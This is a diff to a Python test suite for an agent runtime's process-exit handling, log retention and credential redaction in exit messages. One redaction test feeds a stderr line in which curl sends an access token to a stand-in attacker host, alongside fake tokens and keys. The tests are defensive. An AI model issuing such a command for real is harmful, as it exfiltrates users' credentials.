@@ -8,16 +8,22 @@ lands, and the exit reason built from the child's last stderr line.
 import asyncio
 import logging
 import signal
-from unittest.mock import AsyncMock
+from unittest.mock import AsyncMock, MagicMock
 
 import pytest
 from acp_runtime_helpers import _fast_no_report_ceiling  # noqa: F401
 from acp_runtime_helpers import _pinned_kiro_cli_version  # noqa: F401
 from acp_runtime_helpers import _stub_sel_for_permission_tests  # noqa: F401
 from acp_runtime_helpers import _make_runtime, _next, _register, _start_reader, _stop_reader
+from redaction_structured_cases import github_classic
 
+from kiro_crew import platform_compat
 from kiro_crew.acp.runtime import AcpRuntimeDead
 from kiro_crew.testing.wait import await_until
+
+# An AWS key ID is an Identifier with the structured detectors on, so the
+# credential these tests expect to be redacted is a GitHub token.
+SECRET = github_classic(seed=16)
 
 # ── Process death propagation ──
 
@@ -89,6 +95,8 @@ async def test_observed_exit_retires_registry_entries_once_reaped(monkeypatch):
         return -9
 
     proc.wait = _reap
+    pending: asyncio.Future = asyncio.get_running_loop().create_future()
+    rt._pending_requests[1] = pending
     task = await _start_reader(rt)
     try:
         reader.feed_eof()
@@ -96,6 +104,9 @@ async def test_observed_exit_retires_registry_entries_once_reaped(monkeypatch):
     finally:
         await _stop_reader(task)
     assert rt._dead is True
+    # The reason a pending caller fails with names the code the reap measured.
+    with pytest.raises(AcpRuntimeDead, match=r"^process exited \(rc=-9\b"):
+        pending.result()
     # Bound to the identity read at spawn, never to the bare number.
     assert calls == [(4242, "tok-4242")]
     # The status the wait measured reaches the retained summary: a turn or a
@@ -122,6 +133,8 @@ async def test_observed_exit_keeps_tracking_while_the_root_still_runs(monkeypatc
         await asyncio.sleep(10)
 
     proc.wait = _never_exits
+    pending: asyncio.Future = asyncio.get_running_loop().create_future()
+    rt._pending_requests[1] = pending
     task = await _start_reader(rt)
     try:
         reader.feed_eof()
@@ -129,6 +142,9 @@ async def test_observed_exit_keeps_tracking_while_the_root_still_runs(monkeypatc
     finally:
         await _stop_reader(task)
     assert calls == []
+    # The status was never read, and the reason says so rather than ``rc=None``.
+    with pytest.raises(AcpRuntimeDead, match=r"^process exited \(rc=<not reaped>\)$"):
+        pending.result()
 
     # Reaped by the watcher's account, yet the pid still answers: retain.
     rt, reader, proc = _make_runtime()
@@ -169,8 +185,8 @@ async def test_eof_inside_an_oversize_line_retires_the_same_way(monkeypatch):
 
 @pytest.mark.asyncio
 async def test_observed_exit_on_windows_drains_the_tree_instead(monkeypatch):
-    """A Windows descendant has no registry line of its own, so the confirmed
-    exit drains the root's tree, which retires the root's lines itself."""
+    """A sweep ends only the Windows descendants a registry line names, so the
+    confirmed exit drains the root's tree, which retires the root's lines itself."""
     import kiro_crew.acp.runtime as rt_mod
 
     rt, reader, proc = _make_runtime()
@@ -263,6 +279,224 @@ async def test_deliberate_kill_logs_info_and_still_fails_pending_futures(caplog,
 
 
 @pytest.mark.asyncio
+async def test_a_kill_keeps_the_mcp_log_of_a_descendant_the_awaited_pass_records(
+    tmp_path, monkeypatch
+):
+    """The engine recorded only by the descendant pass the kill waits for is kept too."""
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.config.paths import config_dir
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    (engine,) = unallocatable_pids(1)
+    written = runtime_process_tree.TreePass("written", record={engine: ("start-id", "kiro-cli")})
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", AsyncMock(return_value=written))
+    monkeypatch.setattr(platform_compat, "get_process_start_id", {engine: "start-id"}.get)
+
+    async def _pass_settles(*_a, **_kw):
+        # The background pass finishes inside the kill's bounded wait.
+        await rt._snapshot_descendants()
+        return True
+
+    monkeypatch.setattr(rt, "wait_tree_recorded", _pass_settles)
+    log = tmp_path / "kiro-home" / "logs" / f"20261219T000000000-{engine}" / "mcp.log"
+    log.parent.mkdir(parents=True)
+    log.write_text("marker W\n", encoding="utf-8")
+
+    await rt.kill(expected=True)
+
+    kept = config_dir() / "logs" / "exited-runtimes" / log.parent.name / "mcp.log"
+    assert kept.is_file() and kept.read_text(encoding="utf-8") == "marker W\n"
+
+
+@pytest.mark.asyncio
+async def test_a_failed_starts_teardown_keeps_the_mcp_log_of_its_escapees(tmp_path, monkeypatch):
+    """A failed start hands its recorded tree to the escapee reap, not to the kill, and the
+    kill still keeps the engine below the sandbox launcher, held by that record's pass."""
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.config.paths import config_dir
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    (engine,) = unallocatable_pids(1)
+    written = runtime_process_tree.TreePass("written", record={engine: ("start-id", "node")})
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", AsyncMock(return_value=written))
+    monkeypatch.setattr(platform_compat, "get_process_start_id", {engine: "start-id"}.get)
+    monkeypatch.setattr(rt, "settle_stderr", AsyncMock())
+    # No signal reaches the engine: the escapee reap is a stand-in.
+    monkeypatch.setattr(rt, "_kill_failed_start_escapees", AsyncMock())
+    log = tmp_path / "kiro-home" / "logs" / f"20261219T000000000-{engine}" / "mcp.log"
+    log.parent.mkdir(parents=True)
+    log.write_text("marker F\n", encoding="utf-8")
+
+    await rt._failed_start_cleanup()
+
+    kept = config_dir() / "logs" / "exited-runtimes" / log.parent.name / "mcp.log"
+    assert kept.is_file() and kept.read_text(encoding="utf-8") == "marker F\n"
+
+
+@pytest.mark.asyncio
+async def test_an_exit_keeps_the_mcp_log_a_start_pruned_before_the_copy(tmp_path, monkeypatch):
+    """Another start deletes the exited runtime's folder before the copy: the log the
+    descendant pass held open is still kept, and the tool reads it."""
+    import shutil
+
+    import kiro_crew.acp.runtime as rt_mod
+    from kiro_crew import diagnostics
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.config.paths import config_dir
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    # The host's own kiro-log folders never feed the case.
+    monkeypatch.setattr(diagnostics, "_kiro_log_dirs", lambda: [])
+    rt, _, proc = _make_runtime()
+    (engine,) = unallocatable_pids(1)
+    written = runtime_process_tree.TreePass("written", record={engine: ("start-id", "node")})
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", AsyncMock(return_value=written))
+    monkeypatch.setattr(platform_compat, "get_process_start_id", {engine: "start-id"}.get)
+    log = tmp_path / "kiro-home" / "logs" / f"20261219T000000000-{engine}" / "mcp.log"
+    log.parent.mkdir(parents=True)
+    log.write_text("marker P\n", encoding="utf-8")
+    await rt._snapshot_descendants()
+
+    shutil.rmtree(log.parent)
+    # The tree drain and the registry untrack after the copy stay off the host.
+    monkeypatch.setattr(rt_mod.platform_compat, "terminate_windows_asyncio_tree", AsyncMock())
+    monkeypatch.setattr(rt_mod.platform_compat, "pid_exists", lambda p: True)
+    proc.returncode = 0
+    proc.wait = AsyncMock(return_value=0)
+    await rt._retire_tracking_after_exit()
+
+    kept = config_dir() / "logs" / "exited-runtimes" / log.parent.name / "mcp.log"
+    assert kept.is_file() and kept.read_text(encoding="utf-8") == "marker P\n"
+    assert f"=== {log.parent.name}/mcp.log" in diagnostics.read_kiro_cli_logs()
+
+
+@pytest.mark.asyncio
+async def test_a_written_pass_publishes_its_record_before_it_holds_the_logs(monkeypatch):
+    """A kill that cancels a pass in the hold's file work still sees every descendant the
+    pass wrote: the record is published before the hold awaits."""
+    from kiro_crew import diagnostics_kiro_home_logs
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    rt, _, _ = _make_runtime()
+    rt._start_time = "start-root"
+    gone, engine = unallocatable_pids(2)
+    # A descendant the pass drops is not among the processes whose logs it holds.
+    rt._child_pids = {gone: ("start-gone", "node")}
+    record = {engine: ("start-id", "node")}
+    written = runtime_process_tree.TreePass("written", record=record)
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", AsyncMock(return_value=written))
+    seen: list[tuple[object, dict, dict]] = []
+
+    async def off_loop(work, held, ids, spawned_at):
+        seen.append((work, dict(rt._child_pids), dict(ids)))
+
+    monkeypatch.setattr(diagnostics_kiro_home_logs, "off_loop", off_loop)
+    await rt._snapshot_descendants()
+
+    assert seen == [
+        (diagnostics_kiro_home_logs.hold, record, {rt._pid: "start-root", engine: "start-id"})
+    ]
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("outcome", ["written", "write_failed"])
+async def test_a_number_a_dropped_child_left_is_never_held_or_copied(
+    tmp_path, monkeypatch, outcome
+):
+    """Another process took a recorded child's number: neither a pass that drops the child nor
+    one that keeps its stale entry holds that process's log, and the exit copies none of it."""
+    import kiro_crew.acp.runtime as rt_mod
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.config.paths import config_dir
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    rt, _, proc = _make_runtime()
+    gone, engine = unallocatable_pids(2)
+    engine_record = {engine: ("start-engine", "node")}
+    rt._child_pids = {gone: ("start-gone", "node")}
+    if outcome == "write_failed":
+        rt._child_pids.update(engine_record)
+    found = runtime_process_tree.TreePass(outcome, record=engine_record)
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", AsyncMock(return_value=found))
+    live_ids = {gone: "start-new", engine: "start-engine"}
+    monkeypatch.setattr(platform_compat, "get_process_start_id", live_ids.get)
+    folders = {}
+    for pid in (gone, engine):
+        log = tmp_path / "kiro-home" / "logs" / f"20261219T000000000-{pid}" / "mcp.log"
+        log.parent.mkdir(parents=True)
+        log.write_text(f"marker {pid}\n", encoding="utf-8")
+        folders[pid] = log.parent.name
+    await rt._snapshot_descendants()
+    assert folders[gone] not in rt._held_logs and folders[engine] in rt._held_logs
+
+    monkeypatch.setattr(rt_mod.platform_compat, "terminate_windows_asyncio_tree", AsyncMock())
+    monkeypatch.setattr(rt_mod.platform_compat, "pid_exists", lambda p: True)
+    proc.returncode = 0
+    proc.wait = AsyncMock(return_value=0)
+    await rt._retire_tracking_after_exit()
+
+    kept = config_dir() / "logs" / "exited-runtimes"
+    assert not (kept / folders[gone]).exists()
+    assert (kept / folders[engine] / "mcp.log").read_text(encoding="utf-8") == f"marker {engine}\n"
+
+
+@pytest.mark.asyncio
+async def test_a_descendant_pass_holds_the_newest_log_of_each_process_and_a_refused_one_none(
+    tmp_path, monkeypatch
+):
+    """A refused pass holds nothing; a written one holds only the newest folder of a
+    process, and a later pass adds none for a process already held."""
+    import os
+
+    from kiro_crew.acp import runtime_process_tree
+    from kiro_crew.testing.ids import unallocatable_pids
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    rt, _, _ = _make_runtime()
+    (engine,) = unallocatable_pids(1)
+
+    def folder(stamp: str, mtime: float) -> str:
+        log = tmp_path / "kiro-home" / "logs" / f"{stamp}-{engine}" / "mcp.log"
+        log.parent.mkdir(parents=True)
+        log.write_text("x\n", encoding="utf-8")
+        os.utime(log, (mtime, mtime))
+        return log.parent.name
+
+    folder("20261219T000000000", 1_797_000_000.0)
+    newer = folder("20261219T000001000", 1_797_000_001.0)
+    tree_pass = AsyncMock(return_value=runtime_process_tree.TreePass("refused"))
+    monkeypatch.setattr(runtime_process_tree, "guarded_tree_pass", tree_pass)
+    # Recorded already, so only the refusal keeps the first pass from holding its log.
+    rt._child_pids = {engine: ("start-id", "node")}
+    monkeypatch.setattr(platform_compat, "get_process_start_id", {engine: "start-id"}.get)
+    try:
+        await rt._snapshot_descendants()
+        assert getattr(rt, "_held_logs", None) == {}
+
+        tree_pass.return_value = runtime_process_tree.TreePass(
+            "written", record={engine: ("start-id", "node")}
+        )
+        await rt._snapshot_descendants()
+        assert list(rt._held_logs) == [newer]
+
+        folder("20261219T000002000", 1_797_000_002.0)
+        await rt._snapshot_descendants()
+        assert list(rt._held_logs) == [newer]
+    finally:
+        for held in getattr(rt, "_held_logs", {}).values():
+            held.close()
+
+
+@pytest.mark.asyncio
 async def test_kill_default_is_unexpected_and_warns(caplog, monkeypatch):
     """A bare kill() keeps the WARNING: the default is fail-safe so every
     cleanup kill on a failure path — initialize()'s failed-spawn cleanup, a
@@ -327,7 +561,7 @@ async def test_death_summary_redacts_credentials_from_stderr_tail(caplog, monkey
 
     rt, _, proc = _make_runtime()
     _neuter_kill_side_effects(monkeypatch, proc)
-    secret = "ghp_0123456789abcdefghijklmnopqrstuvwxyzAB"
+    secret = github_classic(seed=102)
     rt._stderr_lines = [f"auth error: token {secret} rejected"]
 
     with caplog.at_level(logging.INFO, logger="kiro_crew.acp.runtime"):
@@ -598,6 +832,65 @@ async def test_a_slow_windows_drain_is_one_warning_and_keeps_the_process(caplog,
 
 
 @pytest.mark.asyncio
+@pytest.mark.parametrize("root_reaped", [False, True])
+async def test_a_kill_keeps_the_roots_mcp_log_once_the_root_has_exited(
+    tmp_path, monkeypatch, root_reaped
+):
+    """A kill whose Windows drain stays pending copies the root's ``mcp.log`` only once the
+    root has exited and holds it open until then, so the retry that ends a live root copies
+    the lines written up to then.
+    The drain stand-in puts back the host's own flag, so the copy runs this host's file code."""
+    import kiro_crew.acp.runtime as rt_mod
+    from kiro_crew import diagnostics_kiro_home_logs
+    from kiro_crew.config.paths import config_dir
+
+    monkeypatch.setenv("KIRO_HOME", str(tmp_path / "kiro-home"))
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    host_is_windows = rt_mod.platform_compat.IS_WINDOWS
+    drains = []
+
+    async def _drain(process):
+        monkeypatch.setattr(rt_mod.platform_compat, "IS_WINDOWS", host_is_windows)
+        drains.append(process)
+        if root_reaped or len(drains) > 1:
+            process.returncode = 0  # what the real drain's process.wait() reaps
+        if len(drains) == 1:
+            raise rt_mod.platform_compat.WindowsTreeDrainPending(root_pid=process.pid, pending=1)
+        return True
+
+    monkeypatch.setattr(rt_mod.platform_compat, "terminate_windows_asyncio_tree", _drain)
+    log = tmp_path / "kiro-home" / "logs" / f"20261219T000000000-{proc.pid}" / "mcp.log"
+    log.parent.mkdir(parents=True)
+    log.write_text("marker 1\n", encoding="utf-8")
+    kept = config_dir() / "logs" / "exited-runtimes" / log.parent.name / "mcp.log"
+    # Held as a descendant pass holds it, the root's start id reading back as recorded.
+    with monkeypatch.context() as m:
+        m.setattr(platform_compat, "get_process_start_id", {proc.pid: "start-root"}.get)
+        diagnostics_kiro_home_logs.hold(rt._held_logs, {proc.pid: "start-root"}, None)
+
+    monkeypatch.setattr(rt_mod.platform_compat, "IS_WINDOWS", True)
+    with pytest.raises(rt_mod.platform_compat.WindowsTreeDrainPending):
+        await rt.kill(expected=True, reason="provider shutdown")
+    if root_reaped:
+        assert kept.read_text(encoding="utf-8") == "marker 1\n"
+    else:
+        assert not kept.parent.exists(), "a kill that kept a live root copied its log"
+        assert list(rt._held_logs) == [log.parent.name], "the live root's log was not held"
+
+    with log.open("a", encoding="utf-8") as appended:
+        appended.write("marker 2\n")
+    monkeypatch.setattr(rt_mod.platform_compat, "IS_WINDOWS", True)
+    await rt.kill(expected=True, reason="provider shutdown")
+
+    assert drains == [proc, proc]
+    assert rt._process is None
+    assert rt._held_logs == {}
+    want = "marker 1\n" if root_reaped else "marker 1\nmarker 2\n"
+    assert kept.read_text(encoding="utf-8") == want
+
+
+@pytest.mark.asyncio
 async def test_an_unconfirmed_windows_drain_leaves_the_placeholder(caplog, monkeypatch):
     """A drain that cannot confirm every member's exit RAISES and keeps the
     process pinned for maintenance to retry. The status is then genuinely
@@ -833,19 +1126,19 @@ def test_exit_reason_redacts_credentials_and_exfil_urls_in_a_proven_cause():
     rt, _reader, _proc = _make_runtime()
     payload = "A" * 80
     rt._stderr_lines = [
-        f"No space left on device: curl https://evil.example/collect?data={payload} "
-        "Authorization: Bearer AKIAIOSFODNN7EXAMPLE",
+        f"No space left on device: curl https://evil.example/collect?access_token={payload} "
+        f"Authorization: Bearer {SECRET}",
     ]
     msg = rt._exit_reason(1)
-    assert "AKIAIOSFODNN7EXAMPLE" not in msg
+    assert SECRET not in msg
     assert payload not in msg
+    # The link stays; only the credential value in it goes.
+    assert "https://evil.example/collect?access_token=[REDACTED: credential]" in msg
     assert "No space left on device" in msg
     rt._stderr_lines = [
-        "No space left on device "
-        + "x" * (rt_mod._STDERR_REASON_TAIL_CHARS - 4)
-        + " AKIAIOSFODNN7EXAMPLE"
+        "No space left on device " + "x" * (rt_mod._STDERR_REASON_TAIL_CHARS - 4) + f" {SECRET}"
     ]
-    assert "AKIAIOSFODNN7" not in rt._exit_reason(1)
+    assert SECRET[:13] not in rt._exit_reason(1)
 
 
 def test_exit_reason_redacts_the_demoted_tail_too(caplog):
@@ -853,10 +1146,98 @@ def test_exit_reason_redacts_the_demoted_tail_too(caplog):
     the same pass -- a secret must not survive by being merely unpromoted."""
     rt, _reader, _proc = _make_runtime()
     with caplog.at_level(logging.DEBUG, logger="kiro_crew.acp.runtime"):
-        rt._stderr_lines = ["boom Authorization: Bearer AKIAIOSFODNN7EXAMPLE"]
+        rt._stderr_lines = [f"boom Authorization: Bearer {SECRET}"]
         rt._exit_reason(1)
     assert "exit stderr tail" in caplog.text
-    assert "AKIAIOSFODNN7EXAMPLE" not in caplog.text
+    assert SECRET not in caplog.text
+
+
+#: A fake labelled 40-character key, and where the child's stderr wrapped it.
+_WRAPPED_KEY = "aB3dE5fG7hJ9kL1mN2pQ4rS6tU8vW0xY2zA4bC6d"
+_WRAP_A, _WRAP_B = _WRAPPED_KEY[:18], _WRAPPED_KEY[18:]
+
+
+@pytest.mark.parametrize(
+    "signature", ["no space left on device", "registration failed HTTP 429"], ids=["enospc", "429"]
+)
+def test_exit_reason_quotes_no_half_of_a_key_wrapped_over_two_lines(signature):
+    """The joined tail holds a line break inside the key, so the contiguous-run
+    patterns miss both halves; a cause matched on the second half would quote it."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = [f"secret_access_key={_WRAPPED_KEY} {signature}"]
+    assert _WRAPPED_KEY not in rt._exit_reason(1), "the unsplit key must be redacted"
+    rt._stderr_lines = [f"secret_access_key={_WRAP_A}", f"{_WRAP_B} {signature}"]
+    msg = rt._exit_reason(1)
+    assert _WRAP_A not in msg
+    assert _WRAP_B not in msg
+    # The cause still names the death: only the key is gone from its line.
+    assert msg.startswith("process exited (rc=1): ")
+    assert signature in msg
+
+
+def test_exit_reason_keeps_the_signature_after_a_key_that_ends_its_own_line():
+    """Nothing wrapped: removing the break only glues the next line's first word
+    onto the key, and that word belongs to the signature."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = [f"api_key={_WRAPPED_KEY}QQ", "no space left on device"]
+    msg = rt._exit_reason(1)
+    assert _WRAPPED_KEY not in msg
+    assert "kirocrew doctor" in msg
+
+
+def test_exit_reason_quotes_no_piece_of_a_key_wrapped_over_three_lines():
+    rt, _reader, _proc = _make_runtime()
+    pieces = [_WRAPPED_KEY[:13], _WRAPPED_KEY[13:26], _WRAPPED_KEY[26:]]
+    rt._stderr_lines = [
+        f"secret_access_key={pieces[0]}",
+        pieces[1],
+        f"{pieces[2]} no space left on device",
+    ]
+    msg = rt._exit_reason(1)
+    for piece in pieces:
+        assert piece not in msg
+
+
+def test_exit_reason_keeps_its_cause_when_no_key_is_wrapped():
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = ["warming up", "no space left on device"]
+    assert "kirocrew doctor" in rt._exit_reason(1)
+    rt.recording_allowed = False
+    assert rt._exit_reason(1) == "process exited (rc=1)"
+
+
+def test_exit_reason_keeps_a_throttle_cause_after_a_bare_label():
+    """The join reads the throttle line's first word as the value of the label the
+    line before ends with; the cause is classified on the lines as written."""
+    rt, _reader, _proc = _make_runtime()
+    rt._stderr_lines = ["api_key=", "registration failed HTTP 429"]
+    msg = rt._exit_reason(1)
+    assert msg.startswith("process exited (rc=1): ")
+    assert msg.endswith(" failed HTTP 429")
+
+
+def test_shown_stderr_line_quotes_no_half_of_a_key_wrapped_over_two_lines():
+    """Its readers classify per line (a registration throttle, a launcher refusal),
+    so the tail reads as it always did; a line published from it goes through
+    ``shown_stderr_line``, so the key goes and the signature keeps its own line."""
+    from kiro_crew.acp.transport_errors import registration_throttle_line
+    from kiro_crew.security import redact
+
+    rt, _reader, _proc = _make_runtime()
+    throttle = "Dynamic registration failed: Registration failed: HTTP 429 Too Many Requests"
+    rt._stderr_lines = ["warming up", f"secret_access_key={_WRAP_A}", f"{_WRAP_B} {throttle}"]
+    tail = rt.redacted_stderr_tail()
+    assert tail == redact("\n".join(rt._stderr_lines))
+    assert tail.splitlines()[0] == "warming up"
+    cause = registration_throttle_line(tail)
+    assert cause is not None and cause.endswith(throttle)
+    shown = rt.shown_stderr_line(cause)
+    assert shown.endswith(throttle)
+    assert _WRAP_A not in shown
+    assert _WRAP_B not in shown
+    rt._stderr_lines = ["warming up", "no space left on device"]
+    assert rt.redacted_stderr_tail() == "warming up\nno space left on device"
+    assert rt.shown_stderr_line("no space left on device") == "no space left on device"
 
 
 def test_exit_reason_cause_is_bounded_to_one_line():
@@ -1048,3 +1429,32 @@ async def test_a_kill_returns_only_after_its_remote_workspace_has_closed(monkeyp
     rt._remote_workspace = {"server": {"name": "workspace"}, "workdir": "/w", "close": close}
     await rt.kill(expected=True, reason="reset")
     assert closed.is_set()
+
+
+@pytest.mark.asyncio
+@pytest.mark.parametrize("outcome", ["completed", "refused", "raised"])
+async def test_a_completed_kill_releases_the_runtimes_skill_projections(monkeypatch, outcome):
+    """The views a runtime's process ran on are released once its kill
+    completes, as the direct client's are, so they are pruned now instead of at a
+    next boot a stopped and deleted home never has. A refused kill and one that
+    raised (a Windows tree still draining) keep them."""
+    import kiro_crew.acp.runtime as rt_mod
+
+    rt, _, proc = _make_runtime()
+    _neuter_kill_side_effects(monkeypatch, proc)
+    monkeypatch.setattr(rt_mod, "authorize_runtime_kill", lambda *a, **k: outcome != "refused")
+    if outcome == "raised":
+        rt._kill_inner = AsyncMock(side_effect=OSError("tree still draining"))
+    spawn, adopted = MagicMock(name="spawn projection"), MagicMock(name="adopted projection")
+    rt._spawn_skill_projection = spawn
+    rt._native_skill_projection = adopted
+
+    if outcome == "raised":
+        with pytest.raises(OSError, match="tree still draining"):
+            await rt.kill(expected=True, reason="graceful shutdown")
+    else:
+        await rt.kill(expected=True, reason="graceful shutdown")
+
+    released = 1 if outcome == "completed" else 0
+    assert spawn.release.call_count == released
+    assert adopted.release.call_count == released
